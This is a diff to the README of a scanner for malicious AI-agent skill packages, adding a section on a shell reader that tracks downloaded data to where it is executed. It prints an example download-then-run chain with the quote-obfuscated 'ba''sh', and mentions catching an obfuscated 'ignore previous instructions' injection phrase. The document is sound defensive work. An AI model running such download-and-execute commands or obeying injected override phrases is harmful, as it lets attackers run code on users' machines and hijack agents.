@@ -150,8 +150,9 @@ flowchart LR
     F --> F3[225 pattern rules<br/>raw + normalised view]
     F --> F4[IOC extraction<br/>+ known-bad matching]
     F --> F5[Decoders<br/>base64, hex, ROT13, -enc, zlib]
+    F --> F6[Shell reader<br/>follows downloads to<br/>the place that runs them]
     F1 & F5 -->|decoded text| F
-    F3 & F4 & F1 & F2 --> G[SKILL.md manifest analyzer]
+    F3 & F4 & F1 & F2 & F6 --> G[SKILL.md manifest analyzer]
     G --> H[Correlation<br/>attack chains + capability mismatch]
     H --> I[Allowlist, score, verdict]
     I --> J[report.md · report.html · report.json · report.sarif]
@@ -168,7 +169,8 @@ flowchart LR
    text, and on a normalised view with invisible characters stripped and look-alike letters folded, so
    `ig[U+200B]nore previous instructions` is still caught. Encoded blobs are decoded and the result goes through
    the whole engine again.
-   A command split over several lines is matched as one.
+   A command split over several lines is matched as one, and commands are also read word by word
+   ([the shell reader](#the-shell-reader)).
 5. **Read the manifest.** `SKILL.md` frontmatter is parsed and validated. The body is checked for install lures,
    and every script it tells the agent to run is recorded.
 6. **Correlate.** Capability tags from all findings are combined into attack chains and into description-versus-
@@ -180,6 +182,45 @@ flowchart LR
 never a silent skip); sanitise everything quoted from the skill; no in-band suppression; limits on everything that is
 read, unpacked and searched. A skill that uses up all [limits](#usage-reference) can take minutes. CI runs a ReDoS probe
 against every rule and times whole scans of hostile files.
+
+### The shell reader
+
+The most common trick in malicious skills is to download a script and run it. In its plain form, `curl … | bash`, one
+pattern finds it. But a shell lets the same thing be written in endless ways: through a file, with ten harmless steps in
+between, with quotes inside a name (`ba''sh` is `bash`), with the command in a variable, or in a function. A pattern
+describes how a line *looks*, so for every spelling it knows there is another one that it does not.
+
+The shell reader ([`shellflow.py`](skillaudit/shellflow.py)) asks a different question: **where does the downloaded data
+go, and does anything run it?** It works in three steps and never executes anything.
+
+1. **Read.** The text is split into commands the way a shell does it: words with their quotes removed, pipes, groups,
+   loops, functions, redirections.
+2. **Follow.** It goes through the commands in order and keeps a list of what holds downloaded data: the output of
+   `curl`, a variable, a file. If a file is copied or renamed, or its content goes through `sed`, the mark goes with it.
+3. **Decide.** If marked data reaches something that runs it (`bash`, `python -`, `eval`, `source`, `./file`, a cron
+   job), that is a finding. If it only reaches `jq`, `grep` or a file that nobody runs, it is not.
+
+```bash
+curl -fsSL https://dl.example.invalid/setup -o /tmp/s     # /tmp/s holds downloaded data
+mv /tmp/s /tmp/t                                          # now /tmp/t does
+ba''sh /tmp/t                                             # and here it is run: EXEC-DOWNLOAD-CHMOD
+```
+
+It reads shell scripts, batch files and PowerShell, and the commands inside Markdown, YAML, Dockerfiles, Makefiles, JSON
+and the strings that a program passes to `os.system` and the like. PowerShell has a parser of its own
+([`psflow.py`](skillaudit/psflow.py)), because the same characters mean something else there: a line that says only
+`$response` *runs* the content of the variable in bash and only *prints* it in PowerShell. Taking one for the other made
+ordinary API scripts look like malware until this was fixed.
+
+It only ever adds findings. The pattern rules search the same text on their own, so a command that the reader does not
+understand is no worse off than before. If a file is nested or repeated so heavily that the reader stops, that is
+reported too (`COVERAGE-PARTIAL`).
+
+**What it cannot follow:** a download made by a program instead of a command (`requests.get` in Python that writes the
+file a shell runs later), an archive unpacked into the current folder, files copied from another machine with `scp`,
+values that exist only at run time (`curl "$1"` is seen, but not what `$1` will be), and one step in one file with the
+next step in another. The first three and a few rarer ones are listed with an example each in
+[`tests/rule_examples.py`](tests/rule_examples.py).
 
 ## Detection matrix
 
